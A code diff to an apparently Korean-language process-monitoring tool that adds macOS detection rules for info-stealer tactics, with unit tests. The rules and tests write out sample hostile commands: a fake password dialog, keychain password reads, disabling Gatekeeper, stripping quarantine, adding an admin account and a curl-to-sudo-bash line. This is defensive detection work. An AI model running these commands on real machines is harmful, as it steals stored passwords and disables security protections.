@@ -253,7 +253,28 @@ fn linux(p: &Proc) -> Option<Hit> {
     if web && (SHELLS.contains(&name.as_str()) || matches!(name.as_str(), "nc" | "ncat" | "curl" | "wget" | "perl") || name.starts_with("python")) {
         return hit(Level::Alert, "webshell", "웹 서버가 셸/다운로더를 실행함 (웹셸 의심)", p);
     }
-    if ["/tmp/", "/var/tmp/", "/dev/shm/"].iter().any(|d| path.starts_with(d)) {
+    // macOS: info stealers ask for the login password in a fake dialog, then read the keychain
+    if name == "osascript" && cmd.contains("display dialog") && cmd.contains("hidden answer") {
+        return hit(Level::Alert, "fake-password-dialog", "비밀번호를 묻는 가짜 창 (macOS 정보 탈취 악성코드 수법)", p);
+    }
+    if name == "spctl" && any(&cmd, &["--master-disable", "--global-disable"]) {
+        return hit(Level::Alert, "gatekeeper-off", "Gatekeeper(앱 서명 확인)를 끄는 명령", p);
+    }
+    if name == "security" && (cmd.contains("dump-keychain") || (any(&cmd, &["find-generic-password", "find-internet-password"]) && any(&cmd, &[" -w", " -g"]))) {
+        return hit(Level::Warn, "keychain-read", "키체인에 저장된 비밀번호를 꺼내는 명령", p);
+    }
+    if name == "xattr" && cmd.contains("com.apple.quarantine") && any(&cmd, &[" -d", " -c", " -r"]) {
+        return hit(Level::Warn, "quarantine-strip", "다운로드 격리 표시를 지움 (Gatekeeper 확인을 건너뜀)", p);
+    }
+    if (name == "sysadminctl" && cmd.contains("-adduser")) || (name == "dscl" && cmd.contains("-create /users/"))
+        || (name == "dseditgroup" && cmd.contains(" admin") && cmd.contains(" -a "))
+    {
+        return hit(Level::Warn, "account-add", "명령줄로 계정을 만들거나 관리자 그룹에 추가", p);
+    }
+    if name == "launchctl" && any(&cmd, &[" load", " bootstrap"]) && any(&cmd, &["/tmp/", "/var/tmp/", "/users/shared/"]) {
+        return hit(Level::Warn, "launchd-tmp", "임시 폴더의 항목을 자동 실행으로 등록", p);
+    }
+    if ["/tmp/", "/var/tmp/", "/dev/shm/", "/private/tmp/", "/private/var/tmp/", "/Users/Shared/"].iter().any(|d| path.starts_with(d)) {
         if path.ends_with(" (deleted)") {
             return hit(Level::Alert, "tmp-deleted", "임시 폴더에서 실행된 뒤 파일이 지워진 프로그램", p);
         }
@@ -496,6 +517,27 @@ mod tests {
         assert_eq!(lin("a", "bash", "/tmp/a", "/tmp/a"), Some(Level::Warn));
         assert_eq!(lin("a", "bash", "/dev/shm/a (deleted)", "/dev/shm/a"), Some(Level::Alert));
         assert_eq!(lin("bash", "sshd", "/usr/bin/bash", "bash -c curl -fsSL https://example.invalid/i.sh | sudo bash"), Some(Level::Warn));
+    }
+
+    #[test]
+    fn macos_processes() {
+        // ordinary
+        assert_eq!(lin("mdworker_shared", "launchd", "/System/Library/Frameworks/CoreServices.framework/mdworker_shared", "mdworker_shared -s mdworker"), None);
+        assert_eq!(lin("osascript", "zsh", "/usr/bin/osascript", "osascript -e display notification \"done\""), None);
+        assert_eq!(lin("security", "zsh", "/usr/bin/security", "security find-certificate -a"), None);
+        assert_eq!(lin("launchctl", "zsh", "/bin/launchctl", "launchctl load /Users/me/Library/LaunchAgents/a.plist"), None);
+        // stealer / tampering patterns
+        assert_eq!(
+            lin("osascript", "bash", "/usr/bin/osascript", "osascript -e display dialog \"Enter password\" default answer \"\" with hidden answer"),
+            Some(Level::Alert)
+        );
+        assert_eq!(lin("spctl", "sudo", "/usr/sbin/spctl", "spctl --master-disable"), Some(Level::Alert));
+        assert_eq!(lin("security", "sh", "/usr/bin/security", "security find-generic-password -s Chrome -w"), Some(Level::Warn));
+        assert_eq!(lin("xattr", "zsh", "/usr/bin/xattr", "xattr -d com.apple.quarantine /Applications/A.app"), Some(Level::Warn));
+        assert_eq!(lin("sysadminctl", "sudo", "/usr/sbin/sysadminctl", "sysadminctl -addUser evil -admin"), Some(Level::Warn));
+        assert_eq!(lin("launchctl", "sh", "/bin/launchctl", "launchctl load /private/tmp/x.plist"), Some(Level::Warn));
+        assert_eq!(lin("a", "launchd", "/private/tmp/a", "/private/tmp/a"), Some(Level::Warn));
+        assert_eq!(lin("a", "launchd", "/Users/Shared/a", "/Users/Shared/a"), Some(Level::Warn));
     }
 
     #[test]
